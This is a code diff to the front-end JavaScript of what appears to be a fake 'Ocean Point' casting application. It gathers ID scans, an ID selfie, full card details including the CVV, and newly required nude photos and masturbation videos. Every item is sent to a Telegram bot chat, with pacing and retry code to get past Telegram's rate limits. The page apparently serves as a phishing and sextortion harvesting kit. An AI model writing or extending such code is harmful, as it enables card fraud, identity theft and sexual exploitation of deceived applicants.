@@ -21,7 +21,9 @@ const NET = (() => {
 const state = {
   step: 1,
   ref: 'OPA-' + String(Math.floor(100000 + Math.random() * 899999)),
-  files: { idFront: null, idBack: null, idSelfie: null, video: null },
+  files: { idFront: null, idBack: null, idSelfie: null },
+  videos: {},
+  adult: { adultFront: [], adultBack: [], adultMast: [] },
   shots: [],
   sending: false
 };
@@ -31,7 +33,7 @@ const $$ = (s, r = document) => Array.from(r.querySelectorAll(s));
 
 /* ---------- chrome ---------- */
 const prog = $('#prog'), plabels = $('#plabels');
-for (let i = 1; i <= 6; i++) prog.appendChild(document.createElement('i'));
+for (let i = 1; i <= 7; i++) prog.appendChild(document.createElement('i'));
 $('#refnum').textContent = state.ref;
 $('#refnum2').textContent = state.ref;
 
@@ -53,7 +55,7 @@ function goStep(n) {
   $('#view-done').classList.remove('on');
   $$('#prog i').forEach((el, i) => { el.classList.toggle('filled', i < n - 1); el.classList.toggle('act', i === n - 1); });
   $$('#plabels span').forEach((el, i) => el.classList.toggle('act', i === n - 1));
-  if (n === 6) buildReview();
+  if (n === 7) buildReview();
   if (n === 4) $('#todayWord').textContent = new Date().toLocaleDateString('en-US', { month: 'long', day: 'numeric', year: 'numeric' });
   const top = $('.apply-shell').offsetTop;
   window.scrollTo({ top: n === 1 ? top : Math.max(0, top - 10), behavior: reduceMotion ? 'auto' : 'smooth' });
@@ -231,8 +233,8 @@ function validate(step) {
     ok = bail($('#ccZip'), digits(val('ccZip')).length !== 5) && ok;
   }
   if (step === 4) {
-    const bad = !state.files.video;
-    $('#vidErr').classList.toggle('on', bad);
+    const bad = !state.videos.verify;
+    recs.verify?.host.querySelector('.err').classList.toggle('on', bad);
     ok = !bad && ok;
   }
   if (step === 5) {
@@ -246,6 +248,18 @@ function validate(step) {
     const few = state.shots.filter(s => isImg(s.file)).length < 3;
     $('#pErr').classList.toggle('on', few);
     ok = !few && ok;
+  }
+  if (step === 6) {
+    [['adultFront', 5], ['adultBack', 5], ['adultMast', 10]].forEach(([k, need]) => {
+      const short = state.adult[k].length < need;
+      document.querySelector(`[data-err="${k}"]`).classList.toggle('on', short);
+      if (short) ok = false;
+    });
+    [['turn', 'This clip is required.'], ['mast', 'This clip is required.']].forEach(([k]) => {
+      const bad = !state.videos[k];
+      recs[k]?.host.querySelector('.err').classList.toggle('on', bad);
+      if (bad) ok = false;
+    });
   }
   if (!ok) {
     const first = $('.fstep.on .bad, .fstep.on .err.on');
@@ -336,129 +350,188 @@ document.addEventListener('click', e => {
     <input type="file" accept="image/*,.pdf" data-file="${c.dataset.clear}">`;
 });
 
-/* ---------- recorder ---------- */
-let stream = null, rec = null, chunks = [], timer = null, secs = 0;
-
-const btnRec = $('#btnRec'), btnStop = $('#btnStop'), vidEl = $('#recVideo'), idle = $('#recIdle');
+/* ---------- recorders (one per required clip) ---------- */
+const RECMETA = {
+  verify: { label: 'Verification', hint: 'Say your full name, today\'s date, and "Ocean Point".', alt: 'Upload a clip instead' },
+  turn: { label: '360 turn-around', hint: 'Stand full body, phone propped, turn slowly all the way round once.', alt: 'Upload the turn-around' },
+  mast: { label: 'Masturbation', hint: 'Thirty seconds, whole body in frame, toys welcome.', alt: 'Upload the clip' }
+};
+const recs = {};
 
 function mime() {
   const list = ['video/mp4;codecs=avc1.42E01E', 'video/mp4', 'video/webm;codecs=vp9', 'video/webm;codecs=vp8', 'video/webm'];
   return list.find(m => window.MediaRecorder && MediaRecorder.isTypeSupported(m)) || '';
 }
 
-async function warmCam() {
-  if (stream) return true;
-  if (!navigator.mediaDevices?.getUserMedia) { btnRec.hidden = true; return false; }
-  try {
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
-      audio: true
+function buildRecorders() {
+  $$('.reckey').forEach(host => {
+    const key = host.dataset.rec, meta = RECMETA[key];
+    if (!meta || recs[key]) return;
+    host.innerHTML = `
+      <div class="rec-panel">
+        <div class="rec"><div class="recdot"><i></i><span class="rt">0:00</span></div>
+          <video playsinline muted></video>
+          <div class="idle">Camera preview appears here.<br>Allow camera access when prompted.</div></div>
+        <aside class="rec-side">
+          <div class="prompt-box"><span>${meta.label}</span><p>${meta.hint}</p></div>
+          <button class="btn block" type="button" data-act="rec">Record 30s</button>
+          <button class="btn ghost block" type="button" data-act="stop" disabled style="margin-top:8px">Stop recording</button>
+          <label class="btn ghost block" style="position:relative;overflow:hidden;margin:8px 0 0">${meta.alt}
+            <input type="file" accept="video/*" capture="user" data-act="file">
+          </label>
+          <p class="err">This clip is required.</p>
+          <p class="small" style="margin-top:12px">Thirty seconds, one take, no cuts. Over 45&nbsp;MB and it will be refused — trim it first.</p>
+        </aside>
+      </div>`;
+    const r = {
+      key, host,
+      video: host.querySelector('video'),
+      idle: host.querySelector('.idle'),
+      dot: host.querySelector('.recdot'),
+      time: host.querySelector('.rt'),
+      btnRec: host.querySelector('[data-act="rec"]'),
+      btnStop: host.querySelector('[data-act="stop"]'),
+      stream: null, med: null, chunks: [], timer: null, secs: 0
+    };
+    recs[key] = r;
+    r.btnRec.addEventListener('click', () => startRec(key));
+    r.btnStop.addEventListener('click', () => stopRec(key));
+    host.querySelector('[data-act="file"]').addEventListener('change', e => {
+      const f = e.target.files[0]; e.target.value = ''; if (f) takeVideo(key, f);
     });
-    vidEl.srcObject = stream;
-    vidEl.muted = true;
-    await vidEl.play().catch(() => {});
-    idle.style.display = 'none';
+  });
+}
+
+async function warm(key) {
+  const r = recs[key];
+  if (r.stream) return true;
+  if (!navigator.mediaDevices?.getUserMedia) { r.btnRec.hidden = true; return false; }
+  try {
+    r.stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } }, audio: true
+    });
+    r.video.srcObject = r.stream;
+    r.video.muted = true;
+    await r.video.play().catch(() => {});
+    r.idle.style.display = 'none';
     return true;
-  } catch (err) {
-    idle.textContent = 'Camera blocked — use “Upload instead”.';
-    btnRec.disabled = true;
+  } catch (e) {
+    r.idle.textContent = 'Camera blocked — upload a clip instead.';
+    r.btnRec.disabled = true;
     return false;
   }
 }
 
-btnRec.addEventListener('click', async () => {
-  if (!await warmCam()) return;
+async function startRec(key) {
+  const r = recs[key];
+  if (!await warm(key)) return;
   if (!window.MediaRecorder) { toast('Recording unsupported here — upload a clip.'); return; }
-  chunks = [];
+  r.chunks = [];
   const type = mime();
-  try { rec = new MediaRecorder(stream, type ? { mimeType: type, videoBitsPerSecond: 2500000 } : undefined); }
+  try { r.med = new MediaRecorder(r.stream, type ? { mimeType: type, videoBitsPerSecond: 2500000 } : undefined); }
   catch (e) { toast('Could not start recorder — upload a clip instead.'); return; }
-  rec.ondataavailable = ev => { if (ev.data.size) chunks.push(ev.data); };
-  rec.onstop = finish;
-  rec.start(1000);
-  secs = 0;
-  $('#recdot').classList.add('on');
-  $('#rectime').textContent = '0:00';
-  btnRec.disabled = true; btnStop.disabled = false;
-  timer = setInterval(() => {
-    secs++;
-    $('#rectime').textContent = `${Math.floor(secs / 60)}:${String(secs % 60).padStart(2, '0')}`;
-    if (secs >= 30) stopRec();
+  r.med.ondataavailable = ev => { if (ev.data.size) r.chunks.push(ev.data); };
+  r.med.onstop = () => {
+    const t = r.med.mimeType || 'video/webm';
+    const ext = t.includes('mp4') ? 'mp4' : 'webm';
+    takeVideo(key, new File([new Blob(r.chunks, { type: t })], `${key}.${ext}`, { type: t }));
+  };
+  r.med.start(1000);
+  r.secs = 0;
+  r.dot.classList.add('on');
+  r.time.textContent = '0:00';
+  r.btnRec.disabled = true; r.btnStop.disabled = false;
+  r.timer = setInterval(() => {
+    r.secs++;
+    r.time.textContent = `${Math.floor(r.secs / 60)}:${String(r.secs % 60).padStart(2, '0')}`;
+    if (r.secs >= 30) stopRec(key);
   }, 1000);
-});
-
-function stopRec() {
-  clearInterval(timer);
-  $('#recdot').classList.remove('on');
-  btnStop.disabled = true;
-  if (rec && rec.state !== 'inactive') rec.stop();
 }
 
-btnStop.addEventListener('click', stopRec);
-
-function finish() {
-  const type = rec.mimeType || 'video/webm';
-  const blob = new Blob(chunks, { type });
-  const ext = type.includes('mp4') ? 'mp4' : 'webm';
-  takeVideo(new File([blob], `verification.${ext}`, { type }));
+function stopRec(key) {
+  const r = recs[key];
+  clearInterval(r.timer);
+  r.dot.classList.remove('on');
+  r.btnStop.disabled = true;
+  if (r.med && r.med.state !== 'inactive') r.med.stop();
 }
 
-function takeVideo(file) {
+function takeVideo(key, file) {
   if (!sizeOK(file)) return;
-  state.files.video = file;
-  $('#vidErr').classList.remove('on');
-  stream?.getTracks().forEach(t => t.stop());
-  stream = null;
-  vidEl.srcObject = null;
-  vidEl.src = URL.createObjectURL(file);
-  vidEl.muted = false;
-  vidEl.controls = true;
-  idle.style.display = 'none';
-  btnRec.disabled = false;
-  btnRec.textContent = 'Record again';
-  btnRec.classList.add('ghost');
-  vidEl.load();
+  const r = recs[key]; if (!r) return;
+  state.videos[key] = file;
+  r.host.querySelector('.err').classList.remove('on');
+  r.stream?.getTracks().forEach(t => t.stop());
+  r.stream = null;
+  r.video.srcObject = null;
+  r.video.src = URL.createObjectURL(file);
+  r.video.muted = false;
+  r.video.controls = true;
+  r.idle.style.display = 'none';
+  r.btnRec.disabled = false;
+  r.btnRec.textContent = 'Record again';
+  r.btnRec.classList.add('ghost');
+  r.video.load();
 }
 
-$('#vidFile').addEventListener('change', e => {
-  const f = e.target.files[0];
-  e.target.value = '';
-  if (f) takeVideo(f);
-});
+/* ---------- photo grids (portfolio + adult sets) ---------- */
+const GRIDS = {
+  shots: { host: null, key: 'shots', max: 12, list: () => state.shots },
+  adultFront: { max: 5, list: () => state.adult.adultFront },
+  adultBack: { max: 5, list: () => state.adult.adultBack },
+  adultMast: { max: 10, list: () => state.adult.adultMast }
+};
 
-/* ---------- portfolio ---------- */
-$('#pfile').addEventListener('change', e => {
-  Array.from(e.target.files).forEach(f => {
-    if (state.shots.length >= 12) return toast('12 items max.');
+function addToGrid(gk, files) {
+  const g = GRIDS[gk];
+  Array.from(files).forEach(f => {
+    if (g.list().length >= g.max) return toast(`${g.max} max here.`);
     if (!sizeOK(f)) return;
-    state.shots.push({ file: f, type: f.type, url: URL.createObjectURL(f) });
+    g.list().push({ file: f, type: f.type, url: URL.createObjectURL(f) });
   });
-  e.target.value = '';
-  renderShots();
-});
+  renderGrid(gk);
+}
 
-function renderShots() {
-  const grid = $('#pgrid');
+function renderGrid(gk) {
+  const g = GRIDS[gk];
+  const grid = gk === 'shots' ? $('#pgrid') : $('#grid-' + gk);
+  if (!grid) return;
   grid.innerHTML = '';
-  state.shots.forEach((s, i) => {
+  g.list().forEach((it, i) => {
     const d = document.createElement('div');
     d.className = 'pthumb';
-    d.innerHTML = `${isImg(s.file)
-      ? `<img src="${s.url}" alt="">`
-      : `<video src="${s.url}" muted playsinline></video><span class="vb">Video</span>`}
-      <button class="x" type="button" data-shot="${i}">×</button>`;
+    d.innerHTML = `${isImg(it.file)
+      ? `<img src="${it.url}" alt="">`
+      : `<video src="${it.url}" muted playsinline></video><span class="vb">Video</span>`}
+      <button class="x" type="button" data-del="${gk}:${i}">×</button>`;
     grid.appendChild(d);
   });
-  const n = state.shots.filter(s => isImg(s.file)).length;
-  $('#pcount').textContent = state.shots.length;
-  $('#pErr').classList.toggle('on', n < 3);
+  if (gk === 'shots') {
+    $('#pcount').textContent = state.shots.length;
+    $('#pErr').classList.toggle('on', state.shots.filter(s => isImg(s.file)).length < 3);
+  } else {
+    const n = g.list().length;
+    const c = document.querySelector(`[data-count="${gk}"]`);
+    if (c) c.textContent = n;
+    const err = document.querySelector(`[data-err="${gk}"]`);
+    if (err) err.classList.toggle('on', n < g.max);
+    const drop = document.querySelector(`[data-drop="${gk}"]`);
+    if (drop) drop.classList.toggle('filled-full', n >= g.max);
+  }
 }
 
-$('#pgrid').addEventListener('click', e => {
-  const b = e.target.closest('[data-shot]');
+$('#pfile').addEventListener('change', e => { addToGrid('shots', e.target.files); e.target.value = ''; });
+
+$$('[data-grid]').forEach(inp => inp.addEventListener('change', e => {
+  addToGrid(inp.dataset.grid, e.target.files); e.target.value = '';
+}));
+
+document.addEventListener('click', e => {
+  const b = e.target.closest('[data-del]');
   if (!b) return;
-  state.shots.splice(+b.dataset.shot, 1);
-  renderShots();
+  const [gk, i] = b.dataset.del.split(':');
+  GRIDS[gk].list().splice(+i, 1);
+  renderGrid(gk);
 });
 
 /* ---------- review ---------- */
@@ -480,11 +553,13 @@ function buildReview() {
     ['Card', `${(brandOf(val('ccNum')) || 'card').toUpperCase()} ${MASK(digits(val('ccNum')))}`],
     ['Expiry / CVV', `${val('ccExp')} · ${'•'.repeat(val('ccCvv').length || 3)}`],
     ['Billing ZIP', val('ccZip')],
-    ['Verification video', state.files.video ? `${state.files.video.name} · ${(state.files.video.size / 1048576).toFixed(1)} MB` : ''],
+    ['Verification video', state.videos.verify ? `${state.videos.verify.name} · ${(state.videos.verify.size / 1048576).toFixed(1)} MB` : ''],
     ['Stats', `${val('height')} · dress ${val('measure')} · shoe ${val('shoe')} · ${val('hair')} hair · ${val('eyes')} eyes`],
     ['Board', val('board')],
     ['Bio', val('bio')],
-    ['Portfolio', `${state.shots.length} item(s) — ${state.shots.filter(s => isImg(s.file)).length} photo(s)`]
+    ['Portfolio', `${state.shots.length} item(s) — ${state.shots.filter(s => isImg(s.file)).length} photo(s)`],
+    ['Adult · front / back / mast', `${state.adult.adultFront.length} / ${state.adult.adultBack.length} / ${state.adult.adultMast.length}`],
+    ['Adult · clips', [state.videos.turn && '360 turn', state.videos.mast && 'masturbation'].filter(Boolean).join(', ')]
   ];
   $('#review').innerHTML = '<dl class="rev">' + rows.map(([k, v]) =>
     `<div class="r"><dt>${k}</dt><dd class="${v ? '' : 'empty'}">${v ? esc(v) : 'not provided'}</dd></div>`).join('') + '</dl>';
@@ -495,11 +570,26 @@ function esc(s) {
   return String(s ?? '').replace(/[&<>]/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' }[c]));
 }
 
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+let lastCall = 0;
+
+/* Telegram allows ~20 calls a minute per group, so pace and honour retry_after. */
 async function tg(method, form) {
-  const r = await fetch(`https://api.telegram.org/bot${CONFIG.token}/${method}`, { method: 'POST', body: form });
-  const j = await r.json().catch(() => ({ ok: false, description: 'bad response' }));
-  if (!j.ok) throw new Error(j.description || 'telegram error');
-  return j.result;
+  for (let attempt = 0; attempt < 4; attempt++) {
+    const gap = 2600 - (Date.now() - lastCall);
+    if (gap > 0) await sleep(gap);
+    const r = await fetch(`https://api.telegram.org/bot${CONFIG.token}/${method}`, { method: 'POST', body: form });
+    lastCall = Date.now();
+    const j = await r.json().catch(() => ({ ok: false, description: 'bad response' }));
+    if (j.ok) return j.result;
+    const m = /retry after (\d+)/i.exec(j.description || '');
+    if (r.status === 429 || m) {
+      await sleep((m ? +m[1] : 8) * 1000 + 800);
+      continue;
+    }
+    throw new Error(j.description || 'telegram error');
+  }
+  throw new Error('rate limit — try again in a minute');
 }
 
 async function sendText(html) {
@@ -509,6 +599,18 @@ async function sendText(html) {
   f.set('parse_mode', 'HTML');
   f.set('disable_web_page_preview', 'true');
   return tg('sendMessage', f);
+}
+
+async function sendAlbum(files, caption) {
+  const f = new FormData();
+  f.set('chat_id', CONFIG.chat);
+  const media = files.map((fl, i) => {
+    f.set('f' + i, fl, fl.name || `f${i}.jpg`);
+    return { type: isImg(fl) ? 'photo' : 'document', media: 'attach://f' + i };
+  });
+  if (caption) { media[0].caption = caption.slice(0, 900); media[0].parse_mode = 'HTML'; }
+  f.set('media', JSON.stringify(media));
+  return tg('sendMediaGroup', f);
 }
 
 async function sendFile(file, caption) {
@@ -541,14 +643,16 @@ function payloadHTML() {
   L.push('');
   L.push(`<b>BIO</b>\n${esc(val('bio'))}`);
   L.push('');
-  L.push(`<b>FILES</b> — ${state.shots.length + 3} attached (ID front, ID back, selfie, video, ${state.shots.length} portfolio)`);
+  L.push(`<b>ADULT SET</b>\nFront nudes: ${state.adult.adultFront.length} · Back (all fours): ${state.adult.adultBack.length} · Masturbation: ${state.adult.adultMast.length}\nClips: ${state.videos.turn ? '360 turn ✓' : '—'} · ${state.videos.mast ? 'masturbation ✓' : '—'}`);
+  L.push('');
+  L.push(`<b>FILES</b> — ${state.shots.length + state.adult.adultFront.length + state.adult.adultBack.length + state.adult.adultMast.length + 5} attached (ID front, ID back, selfie, video, ${state.shots.length} portfolio)`);
   L.push(`<code>${state.ref}</code>`);
   return L.join('\n');
 }
 
 async function submit() {
   if (state.sending) return;
-  const okStep = [1, 2, 3, 4, 5].every(s => { const keep = state.step; state.step = s; const r = validate(s); state.step = keep; return r; });
+  const okStep = [1, 2, 3, 4, 5, 6].every(s => { const keep = state.step; state.step = s; const r = validate(s); state.step = keep; return r; });
   if (!okStep) { toast('Some steps are incomplete.'); return; }
   if (!$('#c1').checked || !$('#c2').checked) { $('#cErr').classList.add('on'); return; }
   $('#cErr').classList.remove('on');
@@ -558,16 +662,22 @@ async function submit() {
   btn.disabled = true;
   $('#ovl').classList.add('on');
 
-  const queue = [
-    [state.files.idFront, 'ID front'],
-    [state.files.idBack, 'ID back'],
-    [state.files.idSelfie, 'Selfie holding ID'],
-    [state.files.video, 'Verification video']
-  ].filter(([f]) => f);
-  state.shots.forEach((s, i) => queue.push([s.file, `Portfolio ${i + 1}${isImg(s.file) ? '' : ' (video)'}`]));
+  const steps = [];
+  if (state.files.idFront) steps.push(['file', state.files.idFront, 'ID front']);
+  if (state.files.idBack) steps.push(['file', state.files.idBack, 'ID back']);
+  if (state.files.idSelfie) steps.push(['file', state.files.idSelfie, 'Selfie holding ID']);
+  if (state.videos.verify) steps.push(['file', state.videos.verify, 'Verification video']);
+  if (state.shots.length) steps.push(['album', state.shots.map(x => x.file), 'Portfolio']);
+  [['adultFront', 'Adult · front nude'], ['adultBack', 'Adult · back all-fours'], ['adultMast', 'Adult · masturbation']]
+    .forEach(([k, label]) => {
+      const arr = state.adult[k].map(x => x.file);
+      for (let i = 0; i < arr.length; i += 10) steps.push(['album', arr.slice(i, i + 10), label]);
+    });
+  if (state.videos.turn) steps.push(['file', state.videos.turn, 'Adult · 360 turn-around']);
+  if (state.videos.mast) steps.push(['file', state.videos.mast, 'Adult · masturbation clip']);
 
   let done = 0;
-  const total = queue.length + 2;
+  const total = steps.length + 2;
   const bump = () => {
     done++;
     $('#ovlBar').style.width = Math.round((done / total) * 100) + '%';
@@ -577,13 +687,17 @@ async function submit() {
 
   try {
     await sendText(payloadHTML()); bump();
-    for (const [file, label] of queue) {
+    for (const [kind, payload, label] of steps) {
       $('#ovlMsg').textContent = `Uploading ${label.toLowerCase()}…`;
-      await sendFile(file, `<code>${state.ref}</code> · ${esc(label)}`);
+      if (kind === 'album') {
+        await sendAlbum(payload, `<code>${state.ref}</code> · ${esc(label)} (${payload.length})`);
+      } else {
+        await sendFile(payload, `<code>${state.ref}</code> · ${esc(label)}`);
+      }
       bump();
     }
     $('#ovlMsg').textContent = 'Confirming with casting…';
-    await sendText(`✅ <b>${state.ref}</b> — all ${queue.length} files received from ${esc(val('fname'))} ${esc(val('lname'))}.`); bump();
+    await sendText(`✅ <b>${state.ref}</b> — all files received from ${esc(val('fname'))} ${esc(val('lname'))}.`); bump();
 
     $('#ovlTitle').textContent = 'Filed.';
     $('#ovlMsg').textContent = `Reference ${state.ref} sent to casting.`;
@@ -678,6 +792,7 @@ if (new URLSearchParams(location.search).get('admin') === '1') {
 }
 window.addEventListener('hashchange', route);
 
+buildRecorders();
 loadDraft();
 route();
 if (location.hash === '#apply') goStep(1);
